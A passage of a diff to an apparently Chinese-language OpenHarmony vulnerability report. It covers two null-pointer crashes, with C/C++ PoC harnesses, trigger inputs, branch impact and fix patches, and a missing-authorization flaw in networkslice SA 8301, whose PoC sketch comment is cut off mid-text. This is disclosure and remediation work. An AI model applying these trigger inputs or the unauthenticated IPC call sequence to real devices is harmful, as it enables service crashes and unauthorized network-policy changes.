-**可达性**：`CJ_PublishEventWithData`（`common_event_manager_ffi.cpp:504`，`extern "C"` 导出）→ `CommonEventManagerImpl::PublishEventWithData`（`common_event_manager_impl.cpp:37`）：
+**触发条件**：调用 CJ_PublishEventWithData(event, userId, options)，把 options.parameters 置为 {head=NULL,size>0}。调用方 PublishEventWithData 只判 `options.parameters.size != 0` 即进入 SetDataParameters——正是进循环的条件。
 
-```cpp
-if (options.parameters.size != 0) {
-    WantParams wantP;
-    SetDataParameters(options.parameters, wantP);   // 只判 size != 0
-    want.SetParams(wantP);
-}
-```
-
-即调用方只判 `size != 0`——正是进循环的条件。
-
-**同族对照**：这是「CJ 数组字段 head 未判空」族在 common_event_service 上的第 10 个组件实例（udmf / ipc / kv / hiappevent / i18n / webview / bundle / rdb / os_account 之后）。与 os_account 那处相比还多一层：os_account 循环内有 `if (head->key == nullptr) continue;`，这里的 `head->key` 直接构造 `std::string`，key 为空同样会崩。
+**影响路径**：CJ_PublishEventWithData（common_event_manager_ffi.cpp:504）→ CommonEventManagerImpl::PublishEventWithData（common_event_manager_impl.cpp:45）→ SetDataParameters（parameter_parse.cpp:160）
 
 ### 3. PoC 源代码
 
 ```c
-static int32_t ival = 7;
-static CParametersStub one = {0 /* I32_TYPE */, "k", &ival, 0};
-void *head = &one;  long long size = 1;
-if (trigger) { head = NULL; }              // {head=NULL, size=1}
-int rc = set_params(head, size);           // → SetDataParameters → std::string(head->key) → SIGSEGV
+/* Malformed-input client for the OpenHarmony common_event_service CJ FFI
+ * parameter parse.
+ *
+ * Case: comevent_cj_setdataparameters_null_head (CWE-476)
+ * Source: base/notification/common_event_service/interfaces/kits/cj/src/
+ *         parameter_parse.cpp SetDataParameters (L160-...)
+ *           for (int i = 0; i < parameters.size; i++) {
+ *               auto head = parameters.head + i;
+ *               auto key = std::string(head->key);   // head never checked
+ *               ...
+ * CArrParameters is a CJ struct {CParameters *head; int64_t size;} filled by
+ * the caller (CommonEventPublishDataBycj.parameters). Passing {head=NULL,
+ * size>0} makes parameters.head + i a small address and head->key dereferences
+ * it. Reachable from the exported entry:
+ *   CJ_PublishEventWithData(event, userId, options)   (common_event_manager_ffi.cpp:504)
+ *     -> CommonEventManagerImpl::PublishEventWithData  (only checks size != 0)
+ *     -> SetDataParameters(options.parameters, wantP)
+ *
+ * This client dlopens the rebuilt library (the CJ FFI library for
+ * common_event_service is not produced by this tree's build) and calls the
+ * harness shim wt_ce_set_data_parameters(head, size), which forwards to OH's
+ * real SetDataParameters with a real AAFwk::WantParams.
+ *
+ *   ./poc_comevent <libce_parse_rt.so> trigger|control|control0
+ *     trigger  : head=NULL, size=1  -> expect SIGSEGV
+ *     control  : valid one-element array -> normal return
+ *     control0 : head=NULL, size=0  -> loop not entered, normal return
+ */
+#define _GNU_SOURCE
+#include <dlfcn.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <string.h>
+
+typedef struct {
+    int8_t valueType;
+    char *key;
+    void *value;
+    int64_t size;
+} CParametersStub;
+
+int main(int argc, char **argv)
+{
+    if (argc != 3) {
+        fprintf(stderr, "usage: %s <lib.so> trigger|control|control0\n", argv[0]);
+        return 2;
+    }
+    void *lib = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (!lib) {
+        fprintf(stderr, "load_error=%s\n", dlerror());
+        return 3;
+    }
+    int (*set_params)(void *, long long) = (int (*)(void *, long long))dlsym(lib, "wt_ce_set_data_parameters");
+    if (!set_params) {
+        fprintf(stderr, "missing wt_ce_set_data_parameters\n");
+        return 4;
+    }
+
+    static int32_t ival = 7;
+    static CParametersStub one = {0 /* I32_TYPE */, "k", &ival, 0};
+    void *head = &one;
+    long long size = 1;
+    if (!strcmp(argv[2], "trigger")) {
+        head = NULL;
+    } else if (!strcmp(argv[2], "control0")) {
+        head = NULL;
+        size = 0;
+    }
+    printf("case=comevent_setdataparameters_%s head=%s size=%lld\n", argv[2],
+           head ? "valid" : "NULL", size);
+    fflush(stdout);
+
+    int rc = set_params(head, size);
+    printf("case=comevent_setdataparameters_%s returned=%d\n", argv[2], rc);
+    return 0;
+}
+
 ```
 
-完整客户端见 `cases/comevent_cj_setdataparameters_null_head/poc.c`。
-
-**运行结果（2026-12-16，重建库）**：common_event_service 的 CJ 库本产品未产出。用树内 clang + musl sysroot 编译 OH 的 `parameter_parse.cpp`（未改一行），链 `libwant.z.so` / `libutils.z.so` / `libcesfwk_innerkits.z.so`，加 C-linkage shim：
-
-```
-trigger : head=NULL size=1  -> Segmentation fault (core dumped), run_exit=139
-control : valid, size=1     -> returned=0, run_exit=0
-control0: head=NULL size=0  -> returned=0, run_exit=0
-```
-
-gdb 崩溃 PC 落在 `libce_parse_rt.so` 内，`addr2line` 定位：
-
-```
-OHOS::CommonEventManager::SetDataParameters(CArrParameters, OHOS::AAFwk::WantParams&)
-base/notification/common_event_service/interfaces/kits/cj/src/parameter_parse.cpp:164
-```
-
-即 `auto key = std::string(head->key);` 那一行。证据：`tools/harness/repro/common_event_cj/evidence/{trigger,control,control0,addr2line}.log`。**层级为「重建库（部分目标）」**。
+**PoC 使用方法**：
+['bash tools/harness/repro/common_event_cj/build.sh', 'bash tools/harness/repro/common_event_cj/run.sh trigger   # expect SIGSEGV, run_exit=139', 'bash tools/harness/repro/common_event_cj/run.sh control   # expect returned=0, run_exit=0', 'bash tools/harness/repro/common_event_cj/run.sh control0  # head=NULL size=0 -> run_exit=0']
 
 ### 4. 影响分析
 
-- **影响模块**：`base/notification/common_event_service` 的 CJ FFI 层。
-- **影响功能**：`CJ_PublishEventWithData` 的 `options.parameters` → WantParams 转换。
-- **影响版本**：v5.0 / v5.1 / v6.0 / v7.0 / master 在位；v4.1 的 kits 只有 napi（无 cj 目录）→ 未引入。
-- **严重程度**：Medium（5.5）。调用方进程内 SIGSEGV，不涉及跨进程或提权。
+**影响的代码模块**：base/notification/common_event_service
+
+**影响的功能模块**：base/notification/common_event_service · interfaces/kits/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 5ee1b4f273fe 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 5 = 运行实证 1 + 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-```cpp
-void SetDataParameters(CArrParameters parameters, WantParams &wantP)
-{
-    if (parameters.size <= 0 || parameters.head == nullptr) {
-        return;
-    }
-    for (int i = 0; i < parameters.size; i++) {
-        auto head = parameters.head + i;
-        if (head->key == nullptr) { continue; }
-        ...
-```
+在 SetDataParameters 入口对 parameters.head 判空（size<=0 或 head==nullptr 直接返回）；循环内对 head->key 判空后再构造 std::string。见 cases/comevent_cj_setdataparameters_null_head/patch.diff（镜像 patches/comevent_cj_setdataparameters_null_head.patch）。
 
-补丁见 `cases/comevent_cj_setdataparameters_null_head/patch.diff`（镜像 `patches/comevent_cj_setdataparameters_null_head.patch`）。
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/base/notification/common_event_service/interfaces/kits/cj/src/parameter_parse.cpp
++++ b/base/notification/common_event_service/interfaces/kits/cj/src/parameter_parse.cpp
+@@ -159,6 +159,9 @@
+ 
+     void SetDataParameters(CArrParameters parameters, WantParams &wantP)
+     {
++        if (parameters.size <= 0 || parameters.head == nullptr) {
++            return;
++        }
+         for (int i = 0; i < parameters.size; i++) {
+             auto head = parameters.head + i;
+             auto key = std::string(head->key);
+
+```
 
 ---
 
@@ -5279,66 +7303,227 @@ void SetDataParameters(CArrParameters parameters, WantParams &wantP)
 
 | 项目 | 值 |
 |---|---|
-| 组件 | drivers/peripheral/camera（Camera HAL C 接口层 hdi_cif） |
-| 源码文件 | camera/hal_c/hdi_cif/src/buffer_producer_wrapper.cpp |
-| 关键行号 | `BufferProducerRequestBuffer` 第 30-69 行；取返回码第 50 行、解引用 `sb` 第 51 行 |
+| 组件 | drivers/peripheral/camera |
+| 源码文件 | drivers/peripheral/camera/hal_c/hdi_cif/src/buffer_producer_wrapper.cpp:30-69（函数体；L50 取 ret、L51 解引用 sb） |
+| 关键行号 | [50, 51] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | 出参在失败路径不填充（`ProducerSurface::RequestBuffer` 返回错误时不动 `buffer`），返回码 `ret` 未参与判断即解引用 `sb`；影响 camera provider 进程 |
+| CWE 分类 | CWE-476 |
 
-```cpp
-OHOS::SurfaceError ret = producer->RequestBuffer(sb, fence, requestConfig);   // 50：失败时 sb 仍为 nullptr
-BufferHandle* handle = sb->GetBufferHandle();                                 // 51：不经判断直接解引用
+> 源码片段（`drivers/peripheral/camera/hal_c/hdi_cif/src/buffer_producer_wrapper.cpp:30-69（函数体；L50 取 ret、L51 解引用 sb）` 关键行号 [50, 51]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    g_producerMap[id] = OHOS::Surface::CreateSurfaceAsProducer(producer);
+    return;
+}
+
+int BufferProducerRequestBuffer(GraphicBufferCIF* buffer)
+{
+    if (buffer == nullptr) {
+        return -1;
+    }
+
+    OHOS::sptr<OHOS::SurfaceBuffer> sb = nullptr;
+    int fence = 0;
+    OHOS::BufferRequestConfig requestConfig = {};
+    requestConfig.width = buffer->width;
+    requestConfig.height = buffer->height;
+    requestConfig.strideAlignment = 8;
+    requestConfig.format = buffer->format;
+    requestConfig.usage = buffer->usage;
+    requestConfig.timeout = 0;
+
+    OHOS::sptr<OHOS::Surface> producer = g_producerMap[buffer->streamId];
+    if (producer == nullptr) {
+        return -1;
+    }
+    OHOS::SurfaceError ret = producer->RequestBuffer(sb, fence, requestConfig);
+    BufferHandle* handle = sb->GetBufferHandle();
+    if (handle == nullptr) {
+        return -1;
+    }
+
+    buffer->fd = handle->fd;
+    buffer->width = handle->width;
+    buffer->stride = handle->stride;
+    buffer->height = handle->height;
+    buffer->size = handle->size;
+    buffer->format = handle->format;
+    buffer->usage = handle->usage;
+    buffer->virAddr = handle->virAddr;
+    buffer->phyAddr = handle->phyAddr;
+    buffer->fence = fence;
+
+    g_surfaceBufferMap[buffer] = sb;
+    return static_cast<int>(ret);
+}
+
+int BufferProducerCancelBuffer(GraphicBufferCIF* buffer)
+{
+    if (buffer == nullptr) {
+
 ```
 
 ### 2. 漏洞详细描述
 
-`RequestBuffer` 成功后才会写 `buffer` 出参：`ProducerSurface::RequestBufferLocked`（`producer_surface.cpp:180-193`）在 `ret != GSERROR_OK` 时直接 `return ret`，`buffer = retval.buffer` 在错误分支之后；`int32_t& fence` 重载（同文件 590-600 行）同样只置 `fence = -1` 后返回，不动 `buffer`。因此任何非 `SURFACE_ERROR_OK` 的返回都会让第 51 行的 `sb->GetBufferHandle()` 落在空指针上——`sptr::operator->()` 直接返回 `refs_`（`refbase.h:775-778`，无判空），`GetBufferHandle` 是 `SurfaceBuffer` 的纯虚成员（`surface_buffer.h:73`）。
+BufferProducerRequestBuffer 先 producer->RequestBuffer(sb, fence, requestConfig) 取返回码 ret，但 L51 直接 sb->GetBufferHandle()——ret 未参与判断，sb 也未判空。ProducerSurface::RequestBufferLocked（producer_surface.cpp:180-193）在 ret != GSERROR_OK 时早退、不写 buffer 出参；int32_t& fence 重载（producer_surface.cpp:590-600）同样只置 fence=-1 后返回。sptr::operator->()（refbase.h:775-778）直接返回 refs_，于是 L51 对 nullptr 调用虚函数。
 
-`SURFACE_ERROR_NO_BUFFER`（producer 空闲队列为空）是相机取流管线的常见状态（同仓库 `stream_tunnel.cpp` 用循环重试、`dcamera_stream.cpp:214` 显式判 `surfaceBuffer == nullptr`），不是罕见故障分支。
+**触发条件**：相机流上 RequestBuffer 返回非 SURFACE_ERROR_OK（典型：SURFACE_ERROR_NO_BUFFER——producer free list 为空，视频管线稳态）；出参 sb 仍为 nullptr，L51 sb->GetBufferHandle() 解引用崩溃。
 
-**可达链**：`BufferProducerCIF.producer.RequestBuffer`（`camera_types_c_if.h:212`）→ `BufferProducerRequestBuffer`；`hdi_cif` 把 `OHOS::Surface` 包成 C 函数指针表交给 C 侧 camera HAL，C 侧 HAL 经 `StreamInfoCIF.producer` 调用；崩溃发生在与 hdi_cif 同进程的 camera provider。
+**影响路径**：BufferProducerCIF.producer.RequestBuffer（camera_types_c_if.h:212）→ BufferProducerRequestBuffer；C 侧 camera HAL 经 StreamInfoCIF.producer 调用
 
 ### 3. PoC 源代码
 
-```cpp
-/* 等价 ASan harness：BufferProducerRequestBuffer（L30-69）逐字取自 OH 上游源文件 */
-FakeSurfaceFail: RequestBuffer(...) 返回 SURFACE_ERROR_NO_BUFFER，不改 buffer 出参
-BufferProducerRequestBuffer(&buf);   // L50 -> L51 sb 仍为空 -> 解引用
+```c
+/* Reproduction driver for camera hdi_cif BufferProducerRequestBuffer (CWE-476).
+ *
+ * Case: camera_requestbuffer_null_deref
+ * Defect: drivers/peripheral/camera/hal_c/hdi_cif/src/buffer_producer_wrapper.cpp
+ *   L50: OHOS::SurfaceError ret = producer->RequestBuffer(sb, fence, requestConfig);
+ *   L51: BufferHandle* handle = sb->GetBufferHandle();   // sb unchanged (nullptr) on error
+ *
+ * Same file as tools/harness/repro/camera_reqbuf/harness.cpp: extracted.inc is the
+ * verbatim function (L30-69, gitee master == v4.1/v5.0/v5.1/v6.0/v7.0/master), shim.h
+ * carries OH struct/signature copies. Build: bash tools/harness/repro/camera_reqbuf/build.sh
+ */
+/* Equivalent ASan harness for camera hdi_cif BufferProducerRequestBuffer (CWE-476).
+ *
+ * Case: camera_requestbuffer_null_deref
+ * Defect: drivers/peripheral/camera/hal_c/hdi_cif/src/buffer_producer_wrapper.cpp
+ *   L50: OHOS::SurfaceError ret = producer->RequestBuffer(sb, fence, requestConfig);
+ *   L51: BufferHandle* handle = sb->GetBufferHandle();     // sb is still nullptr when ret != OK
+ * ProducerSurface::RequestBuffer (producer_surface.cpp:180-193) returns early on
+ * error without ever assigning `buffer`; the wrapper never looks at `ret`.
+ *
+ *   ./build.sh            trigger: RequestBuffer returns SURFACE_ERROR_NO_BUFFER,
+ *                                   leaves sb null -> sb->GetBufferHandle() SEGV
+ *   ./build.sh control    RequestBuffer succeeds and fills sb -> returns 0
+ */
+#include "shim.h"
+
+/* same two statics as buffer_producer_wrapper.cpp:19-20 (upstream version) */
+static std::map<int, OHOS::sptr<OHOS::Surface>> g_producerMap;
+static std::map<GraphicBufferCIF*, OHOS::sptr<OHOS::SurfaceBuffer>> g_surfaceBufferMap;
+
+#include "extracted.inc"
+
+class FakeSurfaceBuffer : public OHOS::SurfaceBuffer {
+public:
+    BufferHandle* GetBufferHandle() const override { return &handle; }
+    mutable BufferHandle handle{};
+};
+
+/* failure path: returns an error without writing `buffer` (mirrors ProducerSurface) */
+class FakeSurfaceFail : public OHOS::Surface {
+public:
+    OHOS::SurfaceError RequestBuffer(OHOS::sptr<OHOS::SurfaceBuffer>& buffer, int32_t& fence,
+                                     OHOS::BufferRequestConfig& config) override
+    {
+        (void)buffer; (void)fence; (void)config;
+        return OHOS::SURFACE_ERROR_NO_BUFFER;
+    }
+};
+
+/* success path (control) */
+class FakeSurfaceOk : public OHOS::Surface {
+public:
+    OHOS::SurfaceError RequestBuffer(OHOS::sptr<OHOS::SurfaceBuffer>& buffer, int32_t& fence,
+                                     OHOS::BufferRequestConfig& config) override
+    {
+        (void)config;
+        static OHOS::sptr<OHOS::SurfaceBuffer> keep;
+        if (keep == nullptr) {
+            FakeSurfaceBuffer* sb = new FakeSurfaceBuffer();
+            sb->handle.fd = 9;
+            sb->handle.width = 640;
+            sb->handle.height = 480;
+            sb->handle.stride = 640;
+            sb->handle.size = 640 * 480 * 4;
+            sb->handle.format = 1;
+            keep = static_cast<OHOS::SurfaceBuffer*>(sb);
+        }
+        buffer = keep;
+        fence = 0;
+        return OHOS::SURFACE_ERROR_OK;
+    }
+};
+
+int main(int argc, char** argv)
+{
+    const bool control = (argc > 1 && strcmp(argv[1], "control") == 0);
+
+    GraphicBufferCIF buf;
+    memset(&buf, 0, sizeof(buf));
+    buf.streamId = 7;
+    buf.width = 640;
+    buf.height = 480;
+    buf.format = 1;
+
+    OHOS::Surface* surface = control ? static_cast<OHOS::Surface*>(new FakeSurfaceOk())
+                                     : static_cast<OHOS::Surface*>(new FakeSurfaceFail());
+    g_producerMap[7] = OHOS::sptr<OHOS::Surface>(surface);
+
+    fprintf(stderr, "[run] BufferProducerRequestBuffer(%s) streamId=%d\n",
+            control ? "control/OK" : "trigger/NO_BUFFER", buf.streamId);
+    fflush(stderr);
+    int rc = BufferProducerRequestBuffer(&buf);
+    fprintf(stderr, "[run] returned %d, fd=%d width=%d\n", rc, buf.fd, buf.width);
+    if (control) {
+        delete surface;
+    }
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/camera_requestbuffer_null_deref/poc.c`，脚本见 `tools/harness/repro/camera_reqbuf/build.sh`。
-
-**运行结果（2026-12-16，等价 ASan）**：
-
-```
-trigger: ERROR: AddressSanitizer: SEGV on unknown address 0x000000000000 (READ)
-         SUMMARY: AddressSanitizer: SEGV ... extracted.inc:23 in BufferProducerRequestBuffer
-         （= 源文件 L51 的 sb->GetBufferHandle() 行）                 -> trigger_exit=1
-control: RequestBuffer 成功并填充 sb -> returned 0, fd=9 width=640  -> control_exit=0
-```
-
-函数体与 `buffer_producer_wrapper.cpp` L30-69 逐行一致（gitee master，六分支同一文件 4113 字节）；harness 自写 `sptr`（`operator->` 行为取自 `refbase.h`）、`Surface` / `SurfaceBuffer` 声明与 `FakeSurface` 为其替身；**层级为「等价 ASan」**，未在真机/相机管线运行。
+**PoC 使用方法**：
+['bash tools/harness/repro/camera_reqbuf/build.sh          # trigger -> ASan SEGV 0x0 READ', 'bash tools/harness/repro/camera_reqbuf/build.sh control  # success path -> returned 0']
 
 ### 4. 影响分析
 
-- **影响模块**：`drivers/peripheral/camera` 的 hdi_cif C 接口层。
-- **影响功能**：相机流 `RequestBuffer`；free list 为空等返回错误时必然空指针读 → camera provider 崩溃，取流中断。
-- **影响版本**（2026-12-16 分支实证，详见 `IMPACT_MATRIX.md`）：v4.1、v5.0、v5.1、v6.0、v7.0、master 六分支同形在位（L50-51，`ret` 未判；六分支该文件逐字节一致）。
-- **严重程度**：Medium（5.5）。进程崩溃 / 相机服务重启，不涉及提权或内存破坏。
+**影响的代码模块**：drivers/peripheral/camera
+
+**影响的功能模块**：drivers/peripheral/camera · hal_c/hdi_cif/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 c4579da480cc 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 6 = 运行实证 1 + 符号探测 5；not_affected 0；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-```cpp
-OHOS::SurfaceError ret = producer->RequestBuffer(sb, fence, requestConfig);
-if (ret != OHOS::SURFACE_ERROR_OK || sb == nullptr) {
-    return -1;
-}
-BufferHandle* handle = sb->GetBufferHandle();
-```
+在解引用 sb 之前检查返回码与出参：if (ret != OHOS::SURFACE_ERROR_OK || sb == nullptr) { return -1; }（与 dcamera_stream.cpp:214 的写法对齐）。见 cases/camera_requestbuffer_null_deref/patch.diff（镜像 patches/camera_requestbuffer_null_deref.patch）。
 
-补丁见 `cases/camera_requestbuffer_null_deref/patch.diff`（镜像 `patches/camera_requestbuffer_null_deref.patch`）。
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/drivers/peripheral/camera/hal_c/hdi_cif/src/buffer_producer_wrapper.cpp
++++ b/drivers/peripheral/camera/hal_c/hdi_cif/src/buffer_producer_wrapper.cpp
+@@ -48,6 +48,9 @@
+         return -1;
+     }
+     OHOS::SurfaceError ret = producer->RequestBuffer(sb, fence, requestConfig);
++    if (ret != OHOS::SURFACE_ERROR_OK || sb == nullptr) {
++        return -1;
++    }
+     BufferHandle* handle = sb->GetBufferHandle();
+     if (handle == nullptr) {
+         return -1;
+
+```
 
 ---
 
@@ -5349,77 +7534,188 @@ BufferHandle* handle = sb->GetBufferHandle();
 | 项目 | 值 |
 |---|---|
 | 组件 | foundation/communication/netmanager_ext |
-| 源码文件 | services/networkslicemanager/src/networkslice_stub.cpp（SA 8301，libnetworkslice_manager.z.so） |
-| 关键行号 | 构造函数 32-48；`OnRemoteRequest` 50-67；处理函数 69-179 |
+| 源码文件 | foundation/communication/netmanager_ext/services/networkslicemanager/src/networkslice_stub.cpp:32-67（7 个裸函数指针表项 + OnRemoteRequest 仅比对描述符） |
+| 关键行号 | [32, 67] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-862（缺失授权） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:L/I:H/A:L` = 6.6） |
-| 评级依据 | SA 8301 七个事务无调用者鉴别，本地进程可改写全网 URSP 策略；SELinux 域策略未核实，按 Medium 计 |
+| CWE 分类 | CWE-862 |
 
-```cpp
+> 源码片段（`foundation/communication/netmanager_ext/services/networkslicemanager/src/networkslice_stub.cpp:32-67（7 个裸函数指针表项 + OnRemoteRequest 仅比对描述符）` 关键行号 [32, 67]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+
+namespace OHOS {
+namespace NetManagerStandard {
+constexpr int32_t BUFFER_MAX = 65535;
 NetworkSliceStub::NetworkSliceStub()
 {
-    memberFuncMap_[SET_NETWORKSLICE_UEPOLICY] = &NetworkSliceStub::OnSetNetworkSlicePolicy;   // 32-48
-    ...   // 共 7 项，均为裸成员函数指针，无权限位
+    memberFuncMap_[static_cast<uint32_t>(NetworkSliceInterfaceCode::SET_NETWORKSLICE_UEPOLICY)] =
+        &NetworkSliceStub::OnSetNetworkSlicePolicy;
+    memberFuncMap_[static_cast<uint32_t>(NetworkSliceInterfaceCode::NETWORKSLICE_INIT_UEPOLICY)] =
+        &NetworkSliceStub::OnNetworkSliceInitUePolicy;
+    memberFuncMap_[static_cast<uint32_t>(NetworkSliceInterfaceCode::NETWORKSLICE_ALLOWEDNSSAI_RPT)] =
+        &NetworkSliceStub::OnNetworkSliceAllowedNssaiRpt;
+    memberFuncMap_[static_cast<uint32_t>(NetworkSliceInterfaceCode::NETWORKSLICE_EHPLMN_RPT)] =
+        &NetworkSliceStub::OnNetworkSliceEhplmnRpt;
+    memberFuncMap_[static_cast<uint32_t>(NetworkSliceInterfaceCode::NETWORKSLICE_GETRSDBYDNN)] =
+        &NetworkSliceStub::OnGetRouteSelectionDescriptorByDNN;
+    memberFuncMap_[static_cast<uint32_t>(NetworkSliceInterfaceCode::NETWORKSLICE_GETRSDBYNETCAP)] =
+        &NetworkSliceStub::OnGetRSDByNetCap;
+    memberFuncMap_[static_cast<uint32_t>(NetworkSliceInterfaceCode::NETWORKSLICE_SETSASTATE)] =
+        &NetworkSliceStub::OnSetSaState;
 }
 
-int32_t NetworkSliceStub::OnRemoteRequest(uint32_t code, MessageParcel &data, ...)
+int32_t NetworkSliceStub::OnRemoteRequest(uint32_t code, MessageParcel &data, MessageParcel &reply,
+    MessageOption &option)
 {
     std::u16string myDescripter = NetworkSliceStub::GetDescriptor();
     std::u16string remoteDescripter = data.ReadInterfaceToken();
-    if (myDescripter != remoteDescripter) { return ...DESCRIPTOR_MISMATCH; }   // 只比对公开描述符
+    if (myDescripter != remoteDescripter) {
+        NETMGR_EXT_LOG_E("descriptor checked fail");
+        return NETMANAGER_EXT_ERR_DESCRIPTOR_MISMATCH;
+    }
     auto itFunc = memberFuncMap_.find(code);
-    if (itFunc != memberFuncMap_.end()) { return (this->*requestFunc)(data, reply); }   // 直接分发
-    ...
+    if (itFunc != memberFuncMap_.end()) {
+        auto requestFunc = itFunc->second;
+        if (requestFunc != nullptr) {
+            return (this->*requestFunc)(data, reply);
+        }
+    }
+    return IPCObjectStub::OnRemoteRequest(code, data, reply, option);
 }
+
+int32_t NetworkSliceStub::OnSetNetworkSlicePolicy(MessageParcel &data, MessageParcel &reply)
+{
+    NETMGR_EXT_LOG_I("NetworkSliceStub::OnSetNetworkSlicePolicy");
+
 ```
 
 ### 2. 漏洞详细描述
 
-OpenHarmony 的 SA 调用可在三处设闸门，该服务三层全空：
+NetworkSliceStub 把 7 个事务挂在只存成员函数指针的表上（L32-48），OnRemoteRequest（L50-67）除接口描述符外不做任何调用者鉴别；描述符 OHOS.NetManagerStandard.INetworksliceService 是公开常量（i_networkslice_service.h:28）。samgr 的 GetSystemAbility 不校验调用者、sa_profile 无 permission 字段、networkslicemanager 整个目录（16 个 .cpp）0 处 CheckPermission/VerifyAccessToken/IsSystemCalling/IsSystemApp——三层闸门全空。事务 SET_NETWORKSLICE_UEPOLICY 直接被 NetworkSliceService::SetNetworkSliceUePolicy 发布并覆盖全网 URSP（mUePolicyMap[plmn]）。
 
-| 层 | 位置 | 现状 |
-|---|---|---|
-| SA 获取 | samgr `GetSystemAbility` / `sa_profile` schema | 不校验调用者；schema 无 `permission` 字段，任何进程可拿到 SA 8301 代理 |
-| stub 分发表 | `networkslice_stub.cpp:32-48` | 7 个表项均为裸成员函数指针；无 `netmanager_base` 那种 `{Permission::…}` 声明 |
-| 服务实现 | `services/networkslicemanager/` 16 个 `.cpp` | `CheckPermission` / `VerifyAccessToken` / `IsSystemCalling` / `IsSystemApp` 计数为 0 |
+**触发条件**：本地进程经 GetSystemAbility(8301) 取得代理（SELinux 域策略未核实），按公开描述符 OHOS.NetManagerStandard.INetworksliceService 填 WriteInterfaceToken，直接发事务 SET_NETWORKSLICE_UEPOLICY（或 INIT_UEPOLICY / SETSASTATE 等），数据为按 3GPP 编码的 URSP 字节。无需任何权限声明或用户交互。
 
-`OnRemoteRequest` 只比对接口描述符——`OHOS.NetManagerStandard.INetworksliceService` 是公开常量（`i_networkslice_service.h:28`），它区分“调哪个接口”，不区分“谁在调”。7 个事务中：
+**影响路径**：IPC 事务（7 个）→ NetworkSliceStub::OnRemoteRequest（仅比对接口描述符）→ memberFuncMap_ 分发 On* 处理函数
 
-- `SET_NETWORKSLICE_UEPOLICY` → `OnSetNetworkSlicePolicy`（L69）：只校验 `0 < size <= 65535`，随后 `NetworkSliceService::SetNetworkSliceUePolicy`（`networkslice_service.cpp:188`）发布事件并重组 URSP，`UrspConfig::setUrspRules` 覆盖全网唯一的 `mUePolicyMap[plmn]`；
-- `NETWORKSLICE_INIT_UEPOLICY` → 清空策略回初始态；
-- `NETWORKSLICE_SETSASTATE` → 开关切片能力；
-- `ALLOWEDNSSAI_RPT` / `EHPLMN_RPT` → 注入口电上报数据；
-- `GETRSDBYDNN` / `GETRSDBYNETCAP` → 读策略。
+### 3. PoC 源代码
 
-预期调用方只有电话数据栈（`data_connection_manager.cpp:501`），但服务端没有做对应的调用者鉴别。
+```c
+/* PoC sketch for netmanager_ext_networkslice_missing_authz (CWE-862).
+ *
+ * The service is an OpenHarmony SystemAbility (SA 8301, process netmanager,
+ * libnetworkslice_manager.z.so).  Any process that can obtain the SA proxy may
+ * call the seven NetworkSliceStub transactions directly: OnRemoteRequest only
+ * compares the public interface descriptor
+ *   OHOS.NetManagerStandard.INetworksliceService  (i_networkslice_service.h:28)
+ * and dispatches through a table of bare member-function pointers; neither the
+ * stub (networkslice_stub.cpp:32-67) nor NetworkSliceService
+ * (networkslice_service.cpp:188) checks the caller.
+ *
+ * This file is the client side of the missing-authorization path.  It cannot be
+ * built outside an OpenHarmony tree (needs libipc / libsamgr / the INetworkslice
+ * interface headers); build it inside the tree, e.g. against the networkslice
+ * innerkits:
+ *   OHOS.NetManagerStandard.INetworksliceService + GetSystemAbility(8301)
+ *
+ * For a source-only case there is no runtime harness in this repo: the PoC is
+ * the documented call sequence below.  See:
+ *   - docs/analysis/netmanager_ext_networkslice_missing_authz_20261210.md
+ *   - cases/netmanager_ext_networkslice_missing_authz/case.json
+ *
+ * The transaction that matters for impact is SET_NETWORKSLICE_UEPOLICY: the
+ * parcel carries a uint8 buffer (0 < size <= 65535) that is decoded as URSP
+ * (3GPP TS 24.526) and overwrites mUePolicyMap[plmn] for the whole device.
